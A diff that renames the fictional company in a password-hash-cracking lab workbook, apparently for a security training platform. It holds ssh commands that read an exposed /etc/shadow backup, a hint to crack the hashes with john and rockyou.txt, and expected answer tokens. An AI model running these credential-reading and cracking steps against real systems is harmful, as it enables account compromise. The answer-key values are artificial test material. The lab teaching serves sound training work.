@@ -1,4 +1,4 @@
-# Ironforge Systems - Password Hash Cracking
+# Trailline - Password Hash Cracking
 
 !!! note "Workbook generated from the lab definition"
     This walkthrough was generated from `linux-3-2-password-hash-cracking/lab.yaml` and reviewed for
@@ -8,7 +8,7 @@
 
 ## Before You Begin
 
-- [ ] Launched **Ironforge Systems - Password Hash Cracking** in the platform
+- [ ] Launched **Trailline - Password Hash Cracking** in the platform
 - [ ] Opened the lab browser or terminal
 - [ ] You can reach the target shown in the exercise
 - [ ] Estimated time: **45 minutes** · Difficulty: **intermediate**
@@ -21,7 +21,7 @@
 
 ## Scenario
 
-Ironforge Systems, a managed hosting provider in Denver, has a server that
+Trailline, a managed hosting provider in Denver, has a server that
 recently underwent a system backup. The backup process, configured by a
 former sysadmin, copies sensitive files to a world-readable directory.
 
@@ -81,7 +81,7 @@ Expected: `technician`
 **Discover exposed shadow backup**
 
 ```bash
-sshpass -p '{cred.technician.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.technician.user}@<target> 'cat /opt/ironforge/backups/shadow.bak | grep sysadmin | cut -d: -f1' 2>&1
+sshpass -p '{cred.technician.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.technician.user}@<target> 'cat /opt/trailline/backups/shadow.bak | grep sysadmin | cut -d: -f1' 2>&1
 ```
 
 Expected: `sysadmin`
@@ -89,7 +89,7 @@ Expected: `sysadmin`
 **Find token 1 in backup directory**
 
 ```bash
-sshpass -p '{cred.technician.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.technician.user}@<target> 'cat /opt/ironforge/backups/assessment_token.txt' 2>&1
+sshpass -p '{cred.technician.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.technician.user}@<target> 'cat /opt/trailline/backups/assessment_token.txt' 2>&1
 ```
 
 Expected: `cr4ck3d`
@@ -123,7 +123,7 @@ Look for files named shadow, passwd, or anything with .bak extension.
 
 <details><summary>Hint 2 (unlocks after 18 minutes)</summary>
 
-There's a backup of /etc/shadow at /opt/ironforge/backups/shadow.bak.
+There's a backup of /etc/shadow at /opt/trailline/backups/shadow.bak.
 It's world-readable (the vulnerability). Copy the hashes and crack
 them with john: john --wordlist=/usr/share/wordlists/rockyou.txt shadow.bak
 Focus on the sysadmin user - their password is weak.
